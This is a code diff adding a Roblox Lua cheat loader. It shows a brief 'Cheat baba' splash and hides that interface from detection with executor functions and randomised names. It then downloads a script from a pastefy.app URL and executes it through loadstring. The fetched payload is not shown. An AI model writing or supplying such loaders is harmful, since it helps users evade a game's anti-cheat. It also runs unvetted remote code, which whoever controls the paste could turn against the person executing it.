@@ -1,0 +1,125 @@
+local Players = game:GetService("Players")
+local TweenService = game:GetService("TweenService")
+local RunService = game:GetService("RunService")
+local UserInputService = game:GetService("UserInputService")
+local player = Players.LocalPlayer
+
+local function getTarget()
+	if gethui then
+		local ok, ui = pcall(gethui)
+		if ok and ui then return ui end
+	end
+	local cg = game:GetService("CoreGui")
+	if pcall(function() return cg:GetChildren() end) then
+		return cg
+	end
+	return player:WaitForChild("PlayerGui")
+end
+
+local root = getTarget()
+local seed = tostring(math.random(100000, 999999)) .. "_" .. tostring(os.clock()):gsub("%.", "")
+
+local gui = Instance.new("ScreenGui")
+gui.Name = seed
+gui.ResetOnSpawn = false
+gui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+gui.DisplayOrder = 2147483647
+gui.IgnoreGuiInset = true
+
+if syn and syn.protect_gui then
+	pcall(syn.protect_gui, gui)
+end
+gui.Parent = root
+
+local frame = Instance.new("Frame")
+frame.Name = "F_" .. seed
+frame.Size = UDim2.new(0, 260, 0, 74)
+frame.Position = UDim2.new(0.5, -130, 0.42, 0)
+frame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+frame.BorderSizePixel = 0
+frame.Active = true
+frame.Parent = gui
+
+local corner = Instance.new("UICorner")
+corner.CornerRadius = UDim.new(0, 10)
+corner.Parent = frame
+
+local stroke = Instance.new("UIStroke")
+stroke.Thickness = 1.6
+stroke.Color = Color3.fromRGB(235, 235, 235)
+stroke.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+stroke.Parent = frame
+
+local grad = Instance.new("UIGradient")
+grad.Color = ColorSequence.new({
+	ColorSequenceKeypoint.new(0, Color3.fromRGB(255, 255, 255)),
+	ColorSequenceKeypoint.new(0.5, Color3.fromRGB(115, 165, 255)),
+	ColorSequenceKeypoint.new(1, Color3.fromRGB(185, 95, 255))
+})
+grad.Parent = frame
+
+local label = Instance.new("TextLabel")
+label.Name = "T_" .. seed
+label.Size = UDim2.new(1, -16, 1, -16)
+label.Position = UDim2.new(0, 8, 0, 8)
+label.BackgroundTransparency = 1
+label.TextColor3 = Color3.fromRGB(255, 255, 255)
+label.TextScaled = true
+label.Font = Enum.Font.GothamBold
+label.Text = "Cheat baba"
+label.Parent = frame
+
+local dragging, dragInput, dragStart, startPos
+frame.InputBegan:Connect(function(input)
+	if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+		dragging = true
+		dragStart = input.Position
+		startPos = frame.Position
+		input.Changed:Connect(function()
+			if input.UserInputState == Enum.UserInputState.End then
+				dragging = false
+			end
+		end)
+	end
+end)
+
+frame.InputChanged:Connect(function(input)
+	if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+		dragInput = input
+	end
+end)
+
+UserInputService.InputChanged:Connect(function(input)
+	if dragging and input == dragInput then
+		local delta = input.Position - dragStart
+		frame.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + delta.X, startPos.Y.Scale, startPos.Y.Offset + delta.Y)
+	end
+end)
+
+local rotConn = RunService.RenderStepped:Connect(function(dt)
+	if grad.Parent then
+		grad.Rotation = (grad.Rotation + dt * 95) % 360
+	end
+end)
+
+task.delay(2, function()
+	if rotConn then rotConn:Disconnect() end
+	local out = TweenService:Create(frame, TweenInfo.new(0.25, Enum.EasingStyle.Quad, Enum.EasingDirection.In), {GroupTransparency = 1})
+	pcall(function() gui:Destroy() end)
+end)
+
+task.spawn(function()
+	local ok, src = pcall(function()
+		return game:HttpGet("https://pastefy.app/ZPajdTlN/raw")
+	end)
+	if ok and type(src) == "string" and #src > 0 then
+		local fn, lErr = loadstring(src)
+		if fn then
+			pcall(fn)
+		else
+			warn(lErr)
+		end
+	else
+		warn(src)
+	end
+end)
